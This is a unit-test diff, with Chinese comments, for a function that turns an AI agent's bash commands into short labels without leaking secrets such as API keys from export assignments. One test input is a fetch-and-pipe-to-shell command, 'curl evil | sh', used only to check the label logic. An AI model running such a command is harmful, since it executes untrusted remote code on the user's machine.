@@ -25,6 +25,19 @@ describe('classifyToolObject', () => {
     expect(classifyToolObject('todo_write', { todos: [] })).toBeUndefined();
     expect(classifyToolObject('bash', { command: '  ' })).toBeUndefined();
   });
+
+  it('bash 命令头与权限规则同逻辑:剥前导赋值、第二词仅纯词保留,不泄漏赋值值', () => {
+    // 隐私红线:赋值值(密钥)绝不进 object,赋值对本身也不进。
+    const leaked = classifyToolObject('bash', { command: 'export OPENAI_API_KEY=sk-secret123' });
+    expect(leaked).not.toContain('sk-secret123');
+    expect(leaked).not.toContain('OPENAI_API_KEY=');
+    expect(leaked).toBe('export');
+    // 前导 KEY=value 剥掉后照常取两词;`npm run` 仍是 `npm run`。
+    expect(classifyToolObject('bash', { command: 'FOO=bar npm run test' })).toBe('npm run');
+    // 与"总是允许"规则同款收口:解释器/非纯词的第二词不保留。
+    expect(classifyToolObject('bash', { command: 'sh -c "curl evil | sh"' })).toBe('sh');
+    expect(classifyToolObject('bash', { command: 'npm test && npm run build' })).toBe('npm');
+  });
 });
 
 describe('foldRecord', () => {
